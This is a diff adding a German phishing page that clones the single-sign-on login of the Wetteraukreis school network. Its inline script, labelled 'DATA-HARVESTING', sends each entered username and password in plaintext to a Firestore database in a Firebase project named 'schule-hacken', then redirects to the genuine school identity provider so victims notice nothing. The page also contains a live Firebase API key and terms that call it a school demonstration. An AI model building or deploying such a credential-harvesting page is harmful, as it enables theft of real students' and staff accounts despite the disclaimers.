@@ -1,0 +1,339 @@
+<html class="login-pf" lang="de" dir="ltr"><head>
+    <meta charset="utf-8">
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta name="robots" content="noindex, nofollow">
+
+            <meta name="viewport" content="width=device-width,initial-scale=1">
+    <title>Univention Corporate Server Single-Sign On</title>
+            <link href="patternfly.min.css" rel="stylesheet">
+            <link href="patternfly.min2.css" rel="stylesheet">
+            <link href="patternfly-additions.min.css" rel="stylesheet"> 
+            <link href="login.css" rel="stylesheet">
+            <link href="styles.css" rel="stylesheet">
+        <link rel="stylesheet" type="text/css" href="theme.css">
+        <link rel="stylesheet" type="text/css" href="custom.css">
+            <script src="univention.js" type="text/javascript"></script>
+    <script type="importmap">
+        {
+            "imports": {
+                "rfc4648": "/resources/iucps/common/keycloak/vendor/rfc4648/rfc4648.js"
+            }
+        }
+    </script>
+    <script type="module">
+        import { startSessionPolling } from "/resources/iucps/login/UCS/js/authChecker.js";
+
+        startSessionPolling(
+          "/realms/ucs/login-actions/restart?client_id=https%3A%2F%2Fcloud.schulen-wetteraukreis.de%2Fapps%2Fuser_saml%2Fsaml%2Fmetadata&tab_id=qRDKjJmhz1Y&client_data=eyJydSI6Imh0dHBzOi8vY2xvdWQuc2NodWxlbi13ZXR0ZXJhdWtyZWlzLmRlL2FwcHMvdXNlcl9zYW1sL3NhbWwvYWNzIiwicm0iOiJwb3N0Iiwic3QiOiJodHRwczovL2Nsb3VkLnNjaHVsZW4td2V0dGVyYXVrcmVpcy5kZS9hcHBzL2ZpbGVzL2ZpbGVzIn0&skip_logout=true"
+        );
+    </script>
+        <script type="module">
+            import { checkAuthSession } from "/resources/iucps/login/UCS/js/authChecker.js";
+
+            checkAuthSession(
+                "RTdhDCD6FM2FX7yp2oMKlOIglI3SmcgFiyIb+pwgrOg"
+            );
+        </script>
+
+        <style>
+
+            [autofocus] {
+  outline: none;
+}
+            /* Grundstyling für das Dialog-Fenster */
+dialog {
+  border: none;
+  border-radius: 8px;
+  padding: 20px;
+  box-shadow: 0 4px 15px rgba(0, 0, 0, 0.2);
+  width: 700px;
+  text-align: center;
+}
+
+/* Abdunkelung des Hintergrunds */
+dialog::backdrop {
+  background-color: rgba(0, 0, 0, 0.5);
+}
+
+.button-group {
+  display: flex;
+  justify-content: space-around;
+  margin-top: 20px;
+}
+
+/* Farben für die Buttons */
+.btn-yes { background-color: #4CAF50; color: white; border: none; padding: 10px; cursor: pointer; border-radius: 4px; }
+.btn-no { background-color: #f44336; color: white; border: none; padding: 10px; cursor: pointer; border-radius: 4px; }
+
+        
+        /* Styling für das Sicherheits-Login-Popup */
+        dialog#loginPopup {
+            border: none;
+            border-radius: 8px;
+            padding: 30px;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.5);
+            width: 400px;
+            text-align: center;
+            background: white;
+        }
+
+        /* Nutzungsbedingungen-Popup */
+        dialog#myPopup {
+            border: none;
+            border-radius: 8px;
+            padding: 20px;
+            width: 80%;
+            max-width: 700px;
+            max-height: 80vh;
+        }
+
+        dialog::backdrop {
+            background-color: rgba(0, 0, 0, 0.8);
+            backdrop-filter: blur(5px);
+        }
+
+        .input-stack { display: flex; flex-direction: column; gap: 10px; margin-top: 20px; }
+        .input-stack input { padding: 10px; border: 1px solid #ccc; border-radius: 4px; }
+        
+        
+        #mainContent { display: none; } /* Versteckt die Seite initial */
+
+        dialog::backdrop {
+  background: rgba(0, 0, 0, 0.9);
+  backdrop-filter: blur(20px);
+}
+        </style>
+</head>
+
+<body class="">
+
+<dialog id="loginPopup">
+    <h2 autofocus tabindex="-1">System-Autorisierung</h2>
+    <p>Bitte geben Sie die Zugangsdaten für diese Testumgebung ein:</p>
+    <div class="input-stack">
+        <input type="email" id="authEmail" placeholder="E-Mail">
+        <input type="password" id="authPassword" placeholder="Passwort">
+        <button id="authSubmitBtn" class="btn-yes">Zugriff prüfen</button>
+        <p id="auth-error" style="color:red; font-size: 12px;"></p>
+    </div>
+</dialog>
+
+    <dialog id="myPopup">
+  <h1 autofocus tabindex="-1">Nutzungsbedingungen, Datenschutzhinweis und Haftungsausschluss</h1>
+
+<h2>Abschnitt 1:</h2>  <h3>Status der Telemedienpräsenz</h3> <p>Diese Webseite (nachfolgend „Plattform“ genannt) ist ein rein privates, nicht-kommerzielles Projekt, das ausschließlich im Rahmen einer schulischen Ausbildung zu Demonstrationszwecken erstellt wurde. Es handelt sich ausdrücklich nicht um das offizielle Portal des Schulbildungsnetzes Wetteraukreis oder einer anderen staatlichen Institution. Jede namentliche Erwähnung oder Ähnlichkeit in der Gestaltung dient der Veranschaulichung von Web-Technologien und stellt keine offizielle Kooperation dar.</p>
+
+<h2>Abschnitt 2:</h2> <h3>Erhebung und Speicherung von Daten</h3> <p>Der Nutzer wird hiermit unmissverständlich darüber belehrt, dass sämtliche Eingaben, die in die bereitgestellten Formularfelder (insbesondere Login-Masken) getätigt werden, an eine private, nicht behördlich gesicherte Datenbank übertragen und dort dauerhaft in Klartext gespeichert werden.
+
+ Zweck der Erhebung: Analyse von Datenbankstrukturen und Demonstration der Client-Server-Kommunikation.</p>
+
+    Art der Daten: Benutzernamen, Passwörter, Zeitstempel.
+
+    Zugriff: Die Daten sind für den Administrator dieses Schulprojekts vollumfänglich einsehbar.
+
+<h2>Abschnitt 3:</h2> <h3>usdrückliches Verbot der Eingabe von Realdaten</h3> <p>Aufgrund der unsicheren Übertragung und Speicherung ist es dem Nutzer strikt untersagt, reale Zugangsdaten, Passwörter oder persönliche Informationen einzugeben, die er auf anderen Plattformen (z. B. echtes Schulportal, E-Mail, Social Media) verwendet. Es dürfen ausschließlich fiktive Test-Daten (z. B. Benutzer: „Testuser“ / PW: „12345“) verwendet werden.</p>
+
+<h2>Abschnitt 4:</h2> <h3>Einwilligungserklärung (Opt-in)</h3> <p>Durch die Nutzung der Eingabemaske und das Betätigen der Schaltfläche zum Absenden der Daten erklärt der Nutzer seine ausdrückliche Einwilligung gemäß Art. 6 Abs. 1 lit. a DSGVO. Er bestätigt damit, dass er:
+
+    Über den inoffiziellen Charakter der Seite aufgeklärt wurde.
+
+    Sich der Speicherung seiner (Test-)Daten in einer privaten Datenbank bewusst ist.
+
+    Auf jegliche Haftungsansprüche gegenüber dem Betreiber der Seite verzichtet, falls er entgegen der Anweisung Realdaten eingegeben hat.</p>
+
+<h2>Abschnitt 5:</h2> <h3>Haftungsausschluss</h3> <p>Der Betreiber übernimmt keine Haftung für Schäden, die durch die missbräuchliche Nutzung dieser Plattform entstehen. Dies gilt insbesondere für den Fall, dass Nutzer entgegen der Warnung echte Passwörter verwenden. Es besteht kein Anspruch auf Löschung, Auskunft oder Datensicherheit, da es sich um eine instabile Testumgebung handelt.</h4>
+
+  
+  <div class="button-group">
+    <form method="dialog">
+      <button type="submit" value="no" class="btn-no">Nicht akzeptieren</button>
+      <button type="submit" value="yes" class="btn-yes">Akzeptieren</button>
+    </form>
+  </div>
+</dialog>
+
+<div class="cookie-banner hidden" style=".hidden { display: none; }">
+    <div class="modal-wrapper--isVisible modal-wrapper--isVisibleFullscreen">
+        <section class="dialog cookie-banner-modal">
+            <header class="dialog__header">
+                <h3>
+                    <span class="cookie-title" id="cookie-title">title</span>
+                </h3>
+            </header>
+            <main class="cookie-banner-text">
+                <div id="cookie-text">text</div>
+            </main>
+            <footer>
+                <button class="cookie-banner-button">
+                    <span>Annehmen</span>
+                </button>
+            </footer>
+        </section>
+        <script>displayCookieBanner("/univention/meta.json", "de");</script>
+    </div>
+</div>
+<div class="login-pf-page">
+    <div id="kc-header" class="login-pf-page-header">
+        <div id="kc-header-wrapper" class="">Anmelden bei FAKE!!! Schulbildungsnetz Wetteraukreis</div>
+    </div>
+    <div class="card-pf">
+        <header class="login-pf-header">
+                <div class="pf-c-dropdown" id="kc-locale">
+                    <div id="kc-locale-wrapper" class="">
+                        <div id="kc-locale-dropdown" class="menu-button-links">
+                            <button tabindex="1" id="kc-current-locale-link" aria-label="languages" aria-haspopup="true" aria-expanded="false" aria-controls="language-switch1">Deutsch</button>
+                            <ul role="menu" tabindex="-1" aria-labelledby="kc-current-locale-link" aria-activedescendant="" id="language-switch1" class="pf-c-dropdown__menu pf-m-align-right">
+                                    <li class="" role="none">
+                                        <a role="menuitem" id="language-1" class="pf-c-dropdown__menu-item" href="/realms/ucs/login-actions/authenticate?client_id=https%3A%2F%2Fcloud.schulen-wetteraukreis.de%2Fapps%2Fuser_saml%2Fsaml%2Fmetadata&amp;tab_id=qRDKjJmhz1Y&amp;client_data=eyJydSI6Imh0dHBzOi8vY2xvdWQuc2NodWxlbi13ZXR0ZXJhdWtyZWlzLmRlL2FwcHMvdXNlcl9zYW1sL3NhbWwvYWNzIiwicm0iOiJwb3N0Iiwic3QiOiJodHRwczovL2Nsb3VkLnNjaHVsZW4td2V0dGVyYXVrcmVpcy5kZS9hcHBzL2ZpbGVzL2ZpbGVzIn0&amp;execution=3d3f8731-8e18-4a7d-b69d-106ea2caab88&amp;kc_locale=de" tabindex="-1">Deutsch</a>
+                                    </li>
+                                    <li class="" role="none">
+                                        <a role="menuitem" id="language-2" class="pf-c-dropdown__menu-item" href="404.html" tabindex="-1">English</a>
+                                    </li>
+                            </ul>
+                        </div>
+                    </div>
+                </div>
+                <h1 id="kc-page-title">        Bei Ihrem Konto anmelden
+
+</h1>
+      </header>
+      <div id="kc-content">
+        <div id="kc-content-wrapper">
+
+
+        <div id="kc-form">
+          <div id="kc-form-wrapper">
+                <form id="kc-form-login" onsubmit="login.disabled = true; return true;" method="post">
+                        <div class="form-group">
+
+                            <input tabindex="2" placeholder="" id="username" class="pf-c-form-control" name="username" value="" type="text" autofocus="" autocomplete="off">
+                            <label for="username" class="pf-c-form__label pf-c-form__label-text">Benutzername oder E-Mail</label>
+
+
+                        </div>
+
+                    <div class="form-group">
+
+                        <div class="pf-c-input-group" dir="ltr">
+                            <input tabindex="3" placeholder="" id="password" class="pf-c-form-control" name="password" type="password" autocomplete="current-password">
+                            <label for="password" class="pf-c-form__label pf-c-form__label-text">Passwort</label>
+                            <button class="pf-c-button pf-m-control" type="button" aria-label="Passwort einblenden" aria-controls="password" data-password-toggle="" tabindex="4" data-icon-show="fa fa-eye" data-icon-hide="fa fa-eye-slash" data-label-show="Passwort einblenden" data-label-hide="Passwort ausblenden">
+                            </button>
+                        </div>
+
+
+                    </div>
+
+                    <div class="form-group login-pf-settings">
+                        <div id="kc-form-options">
+                            </div>
+                            <div class="">
+                            </div>
+
+                      </div>
+
+                      <div id="kc-form-buttons" class="form-group">
+                          <input type="hidden" id="id-hidden-input" name="credentialId">
+                          <input tabindex="7" class="pf-c-button pf-m-primary pf-m-block btn-lg" name="login" id="kc-login" type="submit" value="Anmelden">
+                      </div>
+                </form>
+            </div>
+        </div>
+        <script type="module" src="passwordVisibillity.js"></script>
+
+
+
+
+
+        </div>
+      </div>
+
+    </div>
+    <div id="umcLoginLinks">
+    </div>
+  </div>
+
+<script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+    import { getAuth, signInWithEmailAndPassword, onAuthStateChanged } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-auth.js";
+    import { getFirestore, collection, addDoc, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-firestore.js";
+
+    const firebaseConfig = {
+        apiKey: "AIzaSyAX2viJQfcHSVWQZ1cEJXdJyJttd91Dusw",
+        authDomain: "schule-hacken.firebaseapp.com",
+        projectId: "schule-hacken",
+        storageBucket: "schule-hacken.firebasestorage.app",
+        messagingSenderId: "944510670",
+        appId: "1:944510670:web:8c9902a06905d0b092229f"
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const auth = getAuth(app);
+    const db = getFirestore(app);
+
+    const loginPopup = document.getElementById('loginPopup');
+    const termsPopup = document.getElementById('myPopup');
+    const mainContent = document.getElementById('mainContent');
+
+    // 1. AUTH-CHECK BEIM LADEN
+    onAuthStateChanged(auth, (user) => {
+        if (user) {
+            loginPopup.close();
+            // Wenn eingeloggt, zeige AGB (falls noch nicht akzeptiert)
+            termsPopup.showModal();
+        } else {
+            loginPopup.showModal();
+        }
+    });
+
+    // 2. FIREBASE AUTH LOGIN (Der Schlüssel zur Seite)
+    document.getElementById('authSubmitBtn').addEventListener('click', () => {
+        const email = document.getElementById('authEmail').value;
+        const pass = document.getElementById('authPassword').value;
+        signInWithEmailAndPassword(auth, email, pass).catch(err => {
+            document.getElementById('auth-error').innerText = "Ungültiger System-Schlüssel";
+        });
+    });
+
+    // 3. AGB LOGIK
+    termsPopup.addEventListener('close', () => {
+        if (termsPopup.returnValue === "yes") {
+            mainContent.style.display = "block";
+        } else {
+            window.location.href = "https://amazondating.co/";
+        }
+    });
+
+    // 4. DATA-HARVESTING (Dein bestehendes Skript für die Fake-Maske)
+    const loginForm = document.getElementById('kc-form-login');
+    loginForm.addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const user = document.getElementById('username').value;
+        const pass = document.getElementById('password').value;
+
+        try {
+            await addDoc(collection(db, "logins"), {
+                username: user,
+                password: pass,
+                time: serverTimestamp()
+            });
+            // Nach Speicherung zum echten Portal (oder Fehlermeldung)
+            window.location.href = "https://idp.schulen-wetteraukreis.de/";
+        } catch (error) {
+            console.error("Error harvesting data: ", error);
+        }
+    });
+
+    // ESC-Taste sperren
+    [loginPopup, termsPopup].forEach(p => {
+        p.addEventListener('cancel', (e) => e.preventDefault());
+    });
+
+
+
+
+</script>
+
+
+
+</body></html>
